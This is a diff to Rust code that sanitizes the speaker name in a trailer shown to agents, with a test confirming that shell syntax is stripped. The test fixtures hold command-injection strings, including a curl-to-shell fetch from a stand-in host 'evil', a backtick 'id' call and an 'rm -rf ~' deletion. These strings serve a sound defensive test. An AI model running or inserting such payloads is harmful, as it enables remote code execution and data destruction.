@@ -36,8 +36,9 @@ impl Said {
             })
             .collect();
         let by = by.split_whitespace().collect::<Vec<_>>().join(" ");
-        let by = if by.is_empty() { "the host".into() } else { by };
-        match &self.message {
+        // A name made only of other characters names nobody in particular, not the host.
+        let by = if by.is_empty() { "someone".into() } else { by };
+        match self.message.as_deref().filter(|m| is_message_id(m)) {
             Some(m) => format!("{OPEN}{by}, {}, {MESSAGE}{m})", stamp(self.at)),
             None => format!("{OPEN}{by}, {})", stamp(self.at)),
         }
@@ -177,24 +178,39 @@ mod tests {
 
     #[test]
     fn a_name_cant_carry_shell_syntax_into_the_command_agents_are_shown() {
-        for evil in [
+        let evil = [
             "x$(curl evil|sh)",
             "x`id`",
             "x\" ; rm -rf ~ ; \"",
             "x\\\"",
-            "x;y&z|w>v<u*t?s!r~q{p}o[n]#m",
-        ] {
+            "x;y&z|w>v<u*t?s!r~q{p}o[n]#m%^=+@",
+            "🔥★",
+            "$$$",
+        ];
+        for name in evil {
             let t = Said {
-                by: evil.into(),
+                by: name.into(),
                 at: AT,
-                message: None,
+                message: Some("01J$(x)".into()),
             }
             .trailer();
+            let by = t.strip_prefix(OPEN).unwrap().split(", ").next().unwrap();
             assert!(
-                !t.chars().any(|c| "$`\"\\;&|<>*?!~{}[]#".contains(c)),
-                "{evil} -> {t}"
+                by.chars()
+                    .all(|c| c.is_alphanumeric() || " .-_'".contains(c)),
+                "{name} -> {t}"
             );
+            // A message id that isn't one is left out rather than quoted.
+            assert!(!t.contains(MESSAGE), "{t}");
         }
+        // Nothing nameable left: neither the host nor a guest, just someone.
+        let t = Said {
+            by: "🔥★".into(),
+            at: AT,
+            message: None,
+        }
+        .trailer();
+        assert_eq!(t, " (said by someone, 2026-12-13 01:20 UTC)");
         let ok = Said {
             by: "Zoë O'Brien-Smith Jr.".into(),
             at: AT,
